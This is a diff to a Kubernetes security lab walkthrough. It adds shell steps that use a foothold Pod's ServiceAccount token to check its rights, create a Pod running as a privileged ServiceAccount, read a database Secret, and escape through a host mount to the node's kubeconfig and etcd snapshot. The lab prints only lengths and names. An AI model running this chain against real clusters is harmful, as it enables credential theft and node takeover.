@@ -365,6 +365,20 @@ through a `SelfSubjectAccessReview`, which any identity may send about itself.
 The token file size is printed, and the token itself is not. The last line
 asks about one named ConfigMap.
 
+```sh
+kubectl -n p05-capstone exec p05-capstone-foothold -- sh -c '
+  ns=$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace)
+  T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+  CA=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+  echo "namespace: $ns"
+  echo "token file: $(wc -c < /var/run/secrets/kubernetes.io/serviceaccount/token) bytes (contents not printed)"
+  echo "Services in the namespace, from env: $(env | grep -c _SERVICE_HOST)"
+  nslookup postgres.$ns.svc.cluster.local 2>&1 | grep -E "^Name|^Address" | tail -2
+  can() { curl -s --max-time 20 --cacert $CA -H "Authorization: Bearer $T" -H "Content-Type: application/json" -X POST https://kubernetes.default.svc/apis/authorization.k8s.io/v1/selfsubjectaccessreviews -d "{\"apiVersion\":\"authorization.k8s.io/v1\",\"kind\":\"SelfSubjectAccessReview\",\"spec\":{\"resourceAttributes\":{\"namespace\":\"$ns\",\"verb\":\"$1\",\"resource\":\"$2\"$3}}}" | grep -o "\"allowed\": *[a-z]*"; }
+  for pair in "create pods" "get secrets" "list secrets" "get configmaps"; do echo "$pair: $(can $pair)"; done
+  echo "get configmap catalog-config: $(can get configmaps ",\"name\":\"catalog-config\"")"'
+```
+
 <!-- gate: output -->
 
 ```
@@ -446,6 +460,17 @@ caller may act as the ServiceAccount named in the spec, and the catalog
 identity does not need to hold any extra right for that. So the create
 succeeds.
 
+```sh
+kubectl create --dry-run=client -o json -f borrow.yaml > borrow.json
+kubectl -n p05-capstone exec -i p05-capstone-foothold -- sh -c '
+  T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+  CA=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+  curl -s -D /tmp/borrow-headers.txt -o /dev/null -w "create the borrowing Pod: HTTP %{http_code}\n" --cacert $CA -H "Authorization: Bearer $T" -H "Content-Type: application/json" -X POST https://kubernetes.default.svc/api/v1/namespaces/p05-capstone/pods --data-binary @-
+  grep -i "^warning:" /tmp/borrow-headers.txt | tr -d "\r"' < borrow.json
+kubectl -n p05-capstone wait --for=condition=Ready pod/p05-capstone-borrow --timeout=180s
+kubectl -n p05-capstone get pod p05-capstone-borrow -o jsonpath='{.spec.serviceAccountName}{"\n"}'
+```
+
 <!-- gate: output -->
 
 ```
@@ -461,6 +486,16 @@ The borrowed Pod's token belongs to `payments-worker-sa`, and that
 ServiceAccount's Role can read Secrets. The lab reads `db-credentials` and
 prints the length of the decoded password, not the password.
 
+```sh
+kubectl -n p05-capstone exec p05-capstone-borrow -- sh -c '
+  NS=p05-capstone
+  T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+  CA=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+  S=$(curl -s --cacert $CA -H "Authorization: Bearer $T" https://kubernetes.default.svc/api/v1/namespaces/$NS/secrets/db-credentials)
+  echo "secret read as payments-worker-sa: $(echo "$S" | grep -c "\"POSTGRES_PASSWORD\"") key(s) found"
+  echo "POSTGRES_PASSWORD decoded: $(echo "$S" | grep -o "\"POSTGRES_PASSWORD\": *\"[^\"]*\"" | cut -d\" -f4 | base64 -d | wc -c) bytes (value not printed)"'
+```
+
 <!-- gate: output -->
 
 ```
@@ -474,6 +509,17 @@ The borrowed Pod's mount is the node container's root. From there the
 kubelet's files and the control plane's kubeconfig are readable by root. The
 lab prints only the names in `admin.conf`, never its keys. The kernel line is
 the kernel of the machine that runs kind, as the node section above predicts.
+
+```sh
+NODE=$(kubectl get nodes -o jsonpath='{.items[0].metadata.name}')
+kubectl -n p05-capstone exec p05-capstone-borrow -- sh -c '
+  echo "kernel seen in the Pod: $(uname -r)"
+  echo "node hostname: $(cat /host/etc/hostname)"
+  echo "kubelet and control-plane files: $(ls /host/etc/kubernetes | tr "\n" " ")"
+  echo "admin.conf names: $(grep -E "name:" /host/etc/kubernetes/admin.conf | sed "s/^ *//" | tr "\n" " ")"
+  touch /host/tmp/p05-capstone-escape-marker && echo "marker written in the node"'
+docker exec "$NODE" ls -l /tmp/p05-capstone-escape-marker | awk '{print "marker in the node container:", $NF}'
+```
 
 <!-- gate: output -->
 
@@ -500,6 +546,13 @@ Secret's bytes are present in plaintext. The grep counts matching lines in the
 whole snapshot, not in this one Secret, so the count shows that the value is
 present, not how many Secrets hold it. The count changes from one snapshot to
 the next, and step 15 shows a different number.
+
+```sh
+docker exec "$NODE" sh -c '
+  echo "etcd snapshot: $(ls /var/lib/etcd/member/snap/ | tr "\n" " ")"
+  echo "k8s:enc: prefix matches: $(grep -a -c "k8s:enc:" /var/lib/etcd/member/snap/db)"
+  echo "plaintext password matches: $(grep -a -c devpassword /var/lib/etcd/member/snap/db)"'
+```
 
 <!-- gate: output -->
 
@@ -541,6 +594,10 @@ the database, which is the flat network this overlay is meant to show.
 
 The foothold's image is named by a tag. The digest the node actually ran is in
 the Pod's status, and that is the value a reviewer should record.
+
+```sh
+kubectl -n p05-capstone get pod p05-capstone-foothold -o jsonpath='{.spec.containers[0].image}{"\n"}{.status.containerStatuses[0].imageID}{"\n"}'
+```
 
 <!-- gate: output -->
 
@@ -699,9 +756,19 @@ spec:
             path: /opt/cni/bin
 ```
 
-The lab loads the kube-bench image onto the node first, with `kind load
-docker-image`. That command prints one line from kind's image loader, and the
-transcript keeps it as printed. The Job then completes.
+Save it as `kube-bench.yaml`. The script first loads the kube-bench image onto
+the node with `kind load docker-image`, and that command prints the one line
+from kind's image loader that opens the output below. You do not need that
+step, because the Job pulls the image by its digest.
+
+```sh
+kubectl apply -f kube-bench.yaml
+kubectl -n p05-capstone-bench wait --for=condition=complete job/kube-bench --timeout=420s
+kubectl -n p05-capstone-bench get job kube-bench -o jsonpath='{.spec.template.spec.containers[0].args}{"\n"}'
+kubectl -n p05-capstone-bench logs job/kube-bench > bench.txt 2>&1
+grep -E "^== Summary|checks (PASS|FAIL|WARN|INFO)" bench.txt
+grep -c "\[FAIL\]" bench.txt
+```
 
 <!-- gate: output -->
 
